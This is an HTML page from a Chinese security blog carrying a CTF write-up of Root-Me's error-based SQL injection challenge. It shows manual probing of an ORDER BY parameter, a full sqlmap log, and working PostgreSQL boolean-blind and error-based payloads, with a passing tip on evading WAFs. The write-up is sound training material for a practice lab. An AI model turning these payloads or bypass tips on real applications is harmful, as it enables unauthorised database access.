@@ -1,0 +1,991 @@
+
+<!doctype html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="EXP 技术博客">
+  
+  <title>【Root-Me】 SQL injection - Error | 眈眈探求</title>
+  <link rel="alternate" type="application/atom+xml" title="眈眈探求 RSS" href="/atom.xml">
+  
+    <link rel="icon" type="image/png" sizes="64x64" href="/images/brand/exp-hacker-favicon-eyes.png?v=exp-hacker-20261208-eyes">
+  
+  <link rel="shortcut icon" href="/favicon.ico?v=exp-hacker-20261208-eyes">
+  <link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png?v=exp-hacker-20261208-eyes">
+  <link rel="stylesheet" href="/workspace.css?v=39acecbf2345">
+  
+  
+    <link rel="preconnect" href="https://cdn.jsdelivr.net">
+    <meta name="workspace-image-cdn" content="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master" data-root="/">
+  
+  <script>
+    const coverPreference = document.cookie.match(/(?:^|;\s*)exp_cover=(on|off)(?:;|$)/);
+    const densityPreference = document.cookie.match(/(?:^|;\s*)exp_density=(compact|standard|relaxed)(?:;|$)/);
+    document.documentElement.dataset.cover = coverPreference?.[1] || 'on';
+    document.documentElement.dataset.density = densityPreference?.[1] || 'relaxed';
+    const imageCDN = document.querySelector('meta[name="workspace-image-cdn"]');
+    if (imageCDN) {
+      const prefix = imageCDN.content + '/';
+      document.addEventListener('error', event => {
+        const image = event.target;
+        if (!(image instanceof HTMLImageElement)) return;
+        const source = image.currentSrc || image.src;
+        if (source.startsWith(prefix)) {
+          image.removeAttribute('srcset');
+          image.src = imageCDN.dataset.root + source.slice(prefix.length);
+        }
+      }, true);
+    }
+  </script>
+  
+    <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-4642672915857408" crossorigin="anonymous" onerror="document.documentElement.dataset.adsUnavailable='true';document.dispatchEvent(new Event('workspace:adsunavailable'))"></script>
+  
+<meta name="generator" content="Hexo 5.1.1"><link rel="stylesheet" href="/css/prism-tomorrow.css" type="text/css">
+<link rel="stylesheet" href="/css/prism-line-numbers.css" type="text/css"></head>
+<body>
+  <a class="skip-link" href="#workspace-main">跳到内容</a>
+  <header class="topbar">
+    <button id="nav-toggle" aria-label="切换导航" aria-controls="explorer" aria-expanded="false">☰</button>
+    <a class="brand" href="/">
+      <img src="/images/brand/exp-hacker-favicon-eyes.png" alt="">
+      <span>眈眈探求</span>
+    </a>
+    <button id="search-toggle" class="search-toggle"><span>⌕ 搜索文章</span><kbd>Ctrl K</kbd></button>
+    <details class="settings">
+      <summary>设置</summary>
+      <div class="settings-panel">
+        <label><input id="cover-toggle" type="checkbox"> 显示文章封面</label>
+        <label>阅读密度
+          <select id="density">
+            <option value="relaxed">舒展</option>
+            <option value="standard">标准</option>
+            <option value="compact">紧凑</option>
+          </select>
+        </label>
+      </div>
+    </details>
+    
+      <a class="github-link" target="_blank" rel="noopener" href="https://github.com/lyy289065406/exp-blog">Fork Me</a>
+    
+  </header>
+  
+  
+  <div class="shell">
+    <nav class="rail" aria-label="主导航">
+      
+        <a href="/" title="推荐首页" aria-label="推荐首页">⌂</a>
+      
+        <a href="/categories/" title="分类" aria-label="分类">▤</a>
+      
+        <a href="/tags/" title="标签" aria-label="标签">#</a>
+      
+        <a href="/archives/" title="归档" aria-label="归档">◷</a>
+      
+        <a href="/about/" title="关于" aria-label="关于">ⓘ</a>
+      
+        <a href="/friends/" title="公开项目" aria-label="公开项目"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#repositories"></use></svg>
+</a>
+      
+      <div class="rail-social" role="group" aria-label="联系与订阅">
+        <a href="https://github.com/lyy289065406" title="GitHub" aria-label="GitHub" target="_blank" rel="noopener noreferrer"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#github"></use></svg>
+</a>
+        <a href="mailto:exp.lqb@foxmail.com" title="邮箱" aria-label="邮箱"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#mail"></use></svg>
+</a>
+        <a href="https://wpa.qq.com/msgrd?v=3&amp;uin=289065406&amp;site=qq&amp;menu=yes" title="QQ" aria-label="QQ" target="_blank" rel="noopener noreferrer"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#qq"></use></svg>
+</a>
+        <button id="wechat-toggle" type="button" aria-label="微信公众号" aria-expanded="false" aria-controls="wechat-card" popovertarget="wechat-card"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#wechat"></use></svg>
+</button>
+        <a href="/atom.xml" title="RSS 订阅" aria-label="RSS 订阅"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#rss"></use></svg>
+</a>
+      </div>
+    </nav>
+    <aside id="explorer" class="explorer">
+      <h2>资源管理器</h2>
+      
+        
+
+  <nav class="site-menu" aria-label="博客菜单">
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>爬虫工具</summary>
+          <div class="site-submenu">
+            <a target="_blank" rel="noopener" href="https://exp-tools.github.io/threat-broadcast/">威胁情报</a><a target="_blank" rel="noopener" href="https://exp-tools.github.io/steam-discount/">STEAM 特惠</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>娱乐资源</summary>
+          <div class="site-submenu">
+            <a target="_blank" rel="noopener" href="https://exp-games.github.io/OldGame-Roms/">怀旧游戏</a><a target="_blank" rel="noopener" href="https://exp-games.github.io/Pokemon-Roms/">口袋妖怪</a><a target="_blank" rel="noopener" href="https://exp-res.github.io/film-tv/">经典影视</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>专题教程</summary>
+          <div class="site-submenu">
+            <a href="https://exp-blog.com/categories/%E4%BB%99%E5%A2%83%E4%BC%A0%E8%AF%B4/">仙境传说</a><a href="https://exp-blog.com/categories/AI/">人工智能</a><a href="https://exp-blog.com/categories/%E9%9F%B3%E4%B9%90/">流行声乐</a><a href="https://exp-blog.com/safe/ctf/ctf-jie-ti-bao-gao-dao-hang/">CTF 解题报告</a><a href="https://exp-blog.com/algorithm/poj-shi-ti-fen-lei/">POJ 解题报告</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>关于</summary>
+          <div class="site-submenu">
+            <a href="/about">关于我</a><a href="/contact">文章解锁指引</a><a target="_blank" rel="noopener" href="https://github.com/sponsors/lyy289065406">请我舔冻柠</a><a target="_blank" rel="noopener" href="https://lyy289065406.github.io/sponsor/">请我饮早茶</a><a target="_blank" rel="noopener" href="https://ko-fi.com/exppoc">请我喝咖啡</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <a target="_blank" rel="noopener" href="https://exp-tools.github.io/site-package/">站长工具</a>
+      
+    
+  </nav>
+
+
+      
+      <h3>技术分类</h3>
+      <nav aria-label="技术分类">
+        <ul class="tree-list">
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E4%BB%99%E5%A2%83%E4%BC%A0%E8%AF%B4/">仙境传说</a>
+              <span class="tree-list-count">43</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/AI/">AI</a>
+              <span class="tree-list-count">33</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%AE%97%E6%B3%95/">算法</a>
+              <span class="tree-list-count">156</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E9%87%91%E8%9E%8D/">金融</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%BD%91%E7%BB%9C%E5%8D%8F%E8%AE%AE/">网络协议</a>
+              <span class="tree-list-count">5</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/CTF/">CTF</a>
+              <span class="tree-list-count">114</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%AE%89%E5%85%A8/">安全</a>
+              <span class="tree-list-count">11</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%9C%B0%E5%A4%96%E6%8E%A2%E7%B4%A2/">地外探索</a>
+              <span class="tree-list-count">1</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BC%80%E5%8F%91-%E5%B7%A5%E5%85%B7/">开发/工具</a>
+              <span class="tree-list-count">12</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BC%80%E5%8F%91-%E8%AF%AD%E8%A8%80/">开发/语言</a>
+              <span class="tree-list-count">19</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%97%85%E8%A1%8C/">旅行</a>
+              <span class="tree-list-count">7</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%AE%B9%E5%99%A8/">容器</a>
+              <span class="tree-list-count">4</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E8%BD%AF%E4%BB%B6%E9%85%8D%E7%BD%AE%E7%AE%A1%E7%90%86/">软件配置管理</a>
+              <span class="tree-list-count">10</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%B7%B1%E5%BA%A6%E5%AD%A6%E4%B9%A0/">深度学习</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%95%B0%E6%8D%AE%E5%BA%93/">数据库</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%BD%91%E7%AB%99%E5%BB%BA%E8%AE%BE/">网站建设</a>
+              <span class="tree-list-count">16</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%B3%BB%E7%BB%9F%E5%B7%A5%E7%A8%8B/">系统工程</a>
+              <span class="tree-list-count">6</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%B3%BB%E7%BB%9F%E6%9E%B6%E6%9E%84/">系统架构</a>
+              <span class="tree-list-count">3</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BF%83%E8%B7%AF%E5%8E%86%E7%A8%8B/">心路历程</a>
+              <span class="tree-list-count">15</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E9%9F%B3%E4%B9%90/">音乐</a>
+              <span class="tree-list-count">31</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%B8%B8%E6%88%8F%E5%BC%80%E5%8F%91/">游戏开发</a>
+              <span class="tree-list-count">6</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%88%AC%E8%99%AB/">爬虫</a>
+              <span class="tree-list-count">3</span>
+            </li>
+          
+        </ul>
+      </nav>
+      
+    </aside>
+    <div class="editor">
+      <nav class="tabs" id="workspace-tabs" aria-label="打开的页面">
+        <a class="tab" href="/">⌂ 推荐首页</a>
+        
+          <span class="tab" aria-current="page">【Root-Me】 SQL injection - Error</span>
+        
+      </nav>
+      <main id="workspace-main">
+<div class="reading has-outline">
+  <article id="workspace-article" 
+    data-copy-min="120"
+    data-copy-origin="眈眈探求" data-copy-author="EXP"
+    data-copy-url="https://exp-blog.com/safe/ctf/rootme/web-server/sql-injection-error/" data-copy-description="本文章著作权归作者所有，任何形式的转载都请注明出处。"
+  >
+    <div class="breadcrumb">
+      <a href="/archives/">文章</a>
+      
+        / <a href="/categories/CTF/">CTF</a>
+      
+    </div>
+    <h1>【Root-Me】 SQL injection - Error</h1>
+    <p class="meta">EXP · 2019-11-21</p>
+    
+      <div class="prose" id="article-body"><ul>
+<li>来源：<a target="_blank" rel="noopener" href="https://www.root-me.org/">Root-Me</a></li>
+<li>题型：<a target="_blank" rel="noopener" href="https://www.root-me.org/en/Challenges/Web-Server/">Web-Server</a></li>
+<li>题目：<a target="_blank" rel="noopener" href="https://www.root-me.org/en/Challenges/Web-Server/SQL-injection-Error">SQL injection - Error</a></li>
+<li>分数：40 Points</li>
+</ul>
+<hr>
+<h2 id="试错"><a href="#试错" class="headerlink" title="试错"></a>试错</h2><p>提示是基于错误的 SQL 注入，就是我们要令 SQL 尽可能报错，通过错误找到有用的信息（即账号密码）进行登陆。</p>
+<p>注入点其实不难找，多试几次就知道在这里（也只有这里）：</p>
+<p><code>http://challenge01.root-me.org/web-serveur/ch34/?action=contents&amp;order=[注入点]</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/01.png"></p>
+<p>从报错可以知道，注入点在 <code>order by</code> 后面，而且还写死了一列 <code>page</code>，导致可控的 payload 不多。</p>
+<p><code>SELECT * FROM contents order by page [注入点]</code></p>
+<blockquote>
+<p>注：表名 <code>contents</code> 不是注入点，若换了其他表名、或添加其他表，则不会触发这个页面请求。</p>
+</blockquote>
+<p>在 order 后面随便增加一些列，如注入 <code>,aaa,bbb,ccc,ddd</code>，虽然得到异常信息，但不是很有用：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/02.png"></p>
+<p>这里还可以利用 <code>order by</code> 的特性，直接利用列号代替列名，看看会有什么效果。</p>
+<p>发现当注入的列号小于 3 的时候，如注入 <code>,1,2</code> ， SQL 是正常执行的：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/03.png"></p>
+<p>但当注入的列号大于 3 的时候，如注入 <code>,3</code> ， SQL 则报错不存在这列，说明 <code>contents</code> 表只有两列：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/04.png"></p>
+<p>由于其中一列是 <code>page</code> ，我猜测另一列是主键 <code>id</code> ，尝试注入 <code>,id,exp</code> ，蒙对了：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/05.png"></p>
+<p>其实到此为止都没得到什么有用的信息，不过我在操作过程中发现，</p>
+<p>注入单引号 <code>'</code> 和双引号 <code>"</code> 除了会引起 SQL 语法错误之外没什么用：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/06.png"><br><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/07.png"></p>
+<p>而只要注入内容中包含分号 <code>;</code> ，就必定会触发攻击检测： <code>attack detected</code> 。</p>
+<p>说明这题 <strong>不允许通过分号注入多条 SQL</strong> ：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/08.png"></p>
+<hr>
+<h2 id="确定数据库类型"><a href="#确定数据库类型" class="headerlink" title="确定数据库类型"></a>确定数据库类型</h2><blockquote>
+<p><strong>为了方便构造 payload ，从这里开始使用 Burp Suite 工具</strong>。</p>
+</blockquote>
+<p>其实一般情况下，SQL 注入要找到有用信息，主要都是通过 <code>union</code> 或分号 <code>;</code> 横向查找系统表。</p>
+<p>但是这题的注入点太蹊跷，在 <code>order by</code> 后面，而且 SQL 没有用括号包围，导致 <code>union</code> 失效。</p>
+<p>而分号 <code>;</code> 则会直接被攻击检测系统拦截。由此看来只能另辟蹊径。</p>
+<p>不过我在随便注入的时候发现，如果注入 <code>OR 1=1</code> ，会触发一个异常：</p>
+<p><code>ERROR:  argument of OR must be type boolean, not type character varying</code></p>
+<p>这个异常信息就很意思了，我搜索了一下，发现 <code>not type character varying</code> 是 <strong>PostgreSql</strong> 数据库特有关键字。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/09.png"></p>
+<hr>
+<h2 id="通过-sqlmap-找到探针"><a href="#通过-sqlmap-找到探针" class="headerlink" title="通过 sqlmap 找到探针"></a>通过 sqlmap 找到探针</h2><blockquote>
+<p>注：PostgreSql 数据库，通常也简称为 pgsql 。</p>
+</blockquote>
+<p>知道数据库类型，就可以针对性注入了。而对于 pgsql ，据我所知可以在 order by 后面注入的 payload 是不多的。</p>
+<p>在这里可以借助 sqlmap 先找到探针。</p>
+<p>如果 Burp Suite 已经加了 sqlmap 插件，可以直接把完整的 HTTP 请求发送到 sqlmap （注意这个请求的 URL 不要注入前面的其他东西，保持题目最原始的参数即可）：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/10.png"><br><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/11.png"></p>
+<p>这里记录了 sqlmap 的扫描结果：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">S:\04_work\BurpSuite>sqlmap.py -r C:\Users\ADMINI~1\AppData\Local\Temp\\1552703940473.req
+        ___
+       __H__
+ ___ ___[(]_____ ___ ___  {1.3.3.23#dev}
+|_ -| . [)]     | .'| . |
+|___|_  [,]_|_|_|__,|  _|
+      |_|V...       |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 10:39:03 /2019-03-16/
+
+[10:39:03] [INFO] parsing HTTP request from 'C:\Users\ADMINI~1\AppData\Local\Temp\\1552703940473.req'
+[10:39:04] [INFO] testing connection to the target URL
+[10:39:05] [INFO] checking if the target is protected by some kind of WAF/IPS
+[10:39:05] [INFO] testing if the target URL content is stable
+[10:39:06] [INFO] target URL content is stable
+[10:39:06] [INFO] testing if GET parameter 'action' is dynamic
+[10:39:06] [INFO] GET parameter 'action' appears to be dynamic
+[10:39:07] [WARNING] heuristic (basic) test shows that GET parameter 'action' might not be injectable
+[10:39:07] [INFO] testing for SQL injection on GET parameter 'action'
+[10:39:07] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[10:39:12] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[10:39:13] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[10:39:15] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[10:39:17] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[10:39:19] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[10:39:21] [INFO] testing 'MySQL >= 5.0 error-based - Parameter replace (FLOOR)'
+[10:39:21] [INFO] testing 'MySQL inline queries'
+[10:39:22] [INFO] testing 'PostgreSQL inline queries'
+[10:39:22] [INFO] testing 'Microsoft SQL Server/Sybase inline queries'
+[10:39:23] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[10:39:24] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[10:39:26] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[10:39:27] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind'
+[10:39:29] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[10:39:31] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[10:39:33] [INFO] testing 'Oracle AND time-based blind'
+[10:39:36] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[10:40:01] [WARNING] GET parameter 'action' does not seem to be injectable
+[10:40:01] [INFO] testing if GET parameter 'order' is dynamic
+[10:40:02] [WARNING] GET parameter 'order' does not appear to be dynamic
+[10:40:02] [INFO] heuristic (basic) test shows that GET parameter 'order' might be injectable (possible DBMS: 'PostgreSQL')
+[10:40:03] [INFO] testing for SQL injection on GET parameter 'order'
+it looks like the back-end DBMS is 'PostgreSQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+for the remaining tests, do you want to include all tests for 'PostgreSQL' extending provided level (1) and risk (1) values? [Y/n] Y
+[10:40:23] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[10:40:28] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[10:40:28] [INFO] testing 'PostgreSQL AND boolean-based blind - WHERE or HAVING clause (CAST)'
+[10:40:31] [WARNING] reflective value(s) found and filtering out
+[10:41:06] [INFO] testing 'PostgreSQL OR boolean-based blind - WHERE or HAVING clause (CAST)'
+[10:41:48] [INFO] testing 'PostgreSQL boolean-based blind - Parameter replace'
+[10:41:49] [INFO] testing 'PostgreSQL boolean-based blind - Parameter replace (original value)'
+[10:41:50] [INFO] testing 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES)'
+[10:41:51] [INFO] testing 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES - original value)'
+[10:41:52] [INFO] testing 'PostgreSQL boolean-based blind - ORDER BY, GROUP BY clause'
+[10:41:54] [INFO] GET parameter 'order' appears to be 'PostgreSQL boolean-based blind - ORDER BY, GROUP BY clause' injectable
+[10:41:54] [INFO] testing 'PostgreSQL error-based - Parameter replace'
+[10:41:55] [INFO] testing 'PostgreSQL error-based - Parameter replace (GENERATE_SERIES)'
+[10:41:55] [INFO] testing 'PostgreSQL error-based - ORDER BY, GROUP BY clause'
+[10:41:56] [INFO] GET parameter 'order' is 'PostgreSQL error-based - ORDER BY, GROUP BY clause' injectable
+[10:41:56] [INFO] testing 'PostgreSQL inline queries'
+[10:41:56] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[10:41:57] [INFO] testing 'PostgreSQL > 8.1 stacked queries'
+[10:41:57] [INFO] testing 'PostgreSQL stacked queries (heavy query - comment)'
+[10:41:58] [INFO] testing 'PostgreSQL stacked queries (heavy query)'
+[10:41:58] [INFO] testing 'PostgreSQL < 8.2 stacked queries (Glibc - comment)'
+[10:41:59] [INFO] testing 'PostgreSQL < 8.2 stacked queries (Glibc)'
+[10:41:59] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[10:42:02] [INFO] testing 'PostgreSQL > 8.1 OR time-based blind'
+[10:42:03] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind (comment)'
+[10:42:03] [INFO] testing 'PostgreSQL > 8.1 OR time-based blind (comment)'
+[10:42:04] [INFO] testing 'PostgreSQL AND time-based blind (heavy query)'
+[10:42:04] [INFO] testing 'PostgreSQL OR time-based blind (heavy query)'
+[10:42:09] [INFO] testing 'PostgreSQL AND time-based blind (heavy query - comment)'
+[10:42:09] [INFO] testing 'PostgreSQL OR time-based blind (heavy query - comment)'
+[10:42:10] [INFO] testing 'PostgreSQL > 8.1 time-based blind - Parameter replace'
+[10:42:10] [INFO] testing 'PostgreSQL time-based blind - Parameter replace (heavy query)'
+[10:42:11] [INFO] testing 'PostgreSQL > 8.1 time-based blind - ORDER BY, GROUP BY clause'
+[10:42:11] [INFO] testing 'PostgreSQL time-based blind - ORDER BY, GROUP BY clause (heavy query)'
+[10:42:12] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[10:42:12] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+GET parameter 'order' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 373 HTTP(s) requests:
+---
+Parameter: order (GET)
+    Type: boolean-based blind
+    Title: PostgreSQL boolean-based blind - ORDER BY, GROUP BY clause
+    Payload: action=contents&order=ASC,(SELECT (CASE WHEN (6759=6759) THEN 1 ELSE 1/(SELECT 0) END))
+
+    Type: error-based
+    Title: PostgreSQL error-based - ORDER BY, GROUP BY clause
+    Payload: action=contents&order=ASC,(CAST((CHR(113)||CHR(118)||CHR(120)||CHR(98)||CHR(113))||(SELECT (CASE WHEN (5026=5026) THEN 1 ELSE 0 END))::text||(CHR(113)||CHR(120)||CHR(120)||CHR(98)||CHR(113)) AS NUMERIC))
+---
+[10:42:31] [INFO] the back-end DBMS is PostgreSQL
+web application technology: Nginx
+back-end DBMS: PostgreSQL
+[10:42:31] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 10:42:31 /2019-03-16/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<blockquote>
+<p>注：某些 CTF 平台会对 <code>sqlmap</code> 等工具进行 WAF 屏蔽，直接结果就是导致扫描失败，所以还是尽可能更多地总结自己 SQLi 的探针。不过即使被 WAF 还是有办法绕过的，例如利用 tamper，或直接找到源站 IP 。</p>
+</blockquote>
+<p>通过 sqlmap 的扫描结果，可以知道这个确实是 PostgreSQL 数据库，且 Web 框架是 Nginx 。</p>
+<p>同时也发现了页面 <a target="_blank" rel="noopener" href="http://challenge01.root-me.org/web-serveur/ch34/?action=contents&amp;order=ASC">http://challenge01.root-me.org/web-serveur/ch34/?action=contents&amp;order=ASC</a> 其实是有两种注入方式的：</p>
+<pre class="line-numbers language-sql"><code class="language-sql"><span class="token comment" spellcheck="true">// 基于布尔盲注，探针是：</span>
+<span class="token keyword">action</span><span class="token operator">=</span>contents<span class="token operator">&amp;</span><span class="token keyword">order</span><span class="token operator">=</span><span class="token keyword">ASC</span><span class="token punctuation">,</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span><span class="token number">6759</span><span class="token operator">=</span><span class="token number">6759</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> <span class="token number">1</span> <span class="token keyword">ELSE</span> <span class="token number">1</span><span class="token operator">/</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span>
+
+<span class="token comment" spellcheck="true">// 基于错误注入，探针是</span>
+<span class="token keyword">action</span><span class="token operator">=</span>contents<span class="token operator">&amp;</span><span class="token keyword">order</span><span class="token operator">=</span>
+<span class="token keyword">ASC</span><span class="token punctuation">,</span><span class="token punctuation">(</span>CAST<span class="token punctuation">(</span><span class="token punctuation">(</span>CHR<span class="token punctuation">(</span><span class="token number">113</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">118</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">120</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">98</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">113</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token operator">||</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span><span class="token number">5026</span><span class="token operator">=</span><span class="token number">5026</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> <span class="token number">1</span> <span class="token keyword">ELSE</span> <span class="token number">0</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span>::<span class="token keyword">text</span><span class="token operator">||</span><span class="token punctuation">(</span>CHR<span class="token punctuation">(</span><span class="token number">113</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">120</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">120</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">98</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">113</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token keyword">AS</span> <span class="token keyword">NUMERIC</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>但既然题目是基于错误的 SQL 注入，布尔盲注的探针就先不管了。</p>
